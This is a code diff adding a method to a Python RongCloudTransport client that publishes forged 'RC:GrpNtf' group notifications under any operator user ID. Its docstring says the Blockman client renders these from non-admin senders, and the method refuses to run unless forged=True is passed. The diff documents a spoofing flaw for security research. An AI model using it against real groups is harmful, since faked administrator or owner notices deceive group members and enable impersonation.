@@ -272,6 +272,67 @@ class RongCloudTransport:
             timeout=timeout,
         )
 
+    def send_group_notification(
+        self,
+        group_id: str,
+        operation: str,
+        *,
+        data: str = "{}",
+        message: str = "",
+        operator_user_id: str | None = None,
+        extra: str | None = None,
+        forged: bool = False,
+        timeout: float = 10.0,
+    ) -> GroupMessageResult:
+        """Publish a forged ``RC:GrpNtf`` notification.
+
+        **Security research only. Do not use this to impersonate staff,
+        owners, or administrators.** The tested Blockman client renders these
+        notifications for non-admin senders. This publishes the notification;
+        it does not perform the group action named by ``operation``.
+        """
+
+        if not forged:
+            raise ValueError(
+                "send_group_notification is an explicitly unsafe research "
+                "feature; pass forged=True to acknowledge that"
+            )
+        target = _validate_group(group_id)
+        op = str(operation).strip()
+        if not op:
+            raise ValueError("operation must not be empty")
+        if len(op) > 64:
+            raise ValueError("operation is too long")
+        payload_data = str(data)
+        if len(payload_data.encode("utf-8")) > 16_384:
+            raise ValueError("notification data is too large")
+        body = str(message)
+        if len(body.encode("utf-8")) > 4096:
+            raise ValueError("notification message is too long")
+        operator = str(operator_user_id or self._resolve_uid()).strip()
+        if not operator.isdigit() or int(operator) <= 0:
+            raise ValueError("operator_user_id must be a positive numeric ID")
+        payload = {
+            "operatorUserId": operator,
+            "operation": op,
+            "data": payload_data,
+            "message": body,
+        }
+        if extra is not None:
+            payload["extra"] = str(extra)[:4096]
+        return self._send_target(
+            target,
+            "",
+            topic="pgMsgP",
+            direct=False,
+            object_name="RC:GrpNtf",
+            content=payload,
+            timeout=timeout,
+        )
+
+    async def async_send_group_notification(self, group_id: str, operation: str, **kwargs: Any) -> GroupMessageResult:
+        return await asyncio.to_thread(self.send_group_notification, group_id, operation, **kwargs)
+
     def recall(
         self,
         group_id: str,
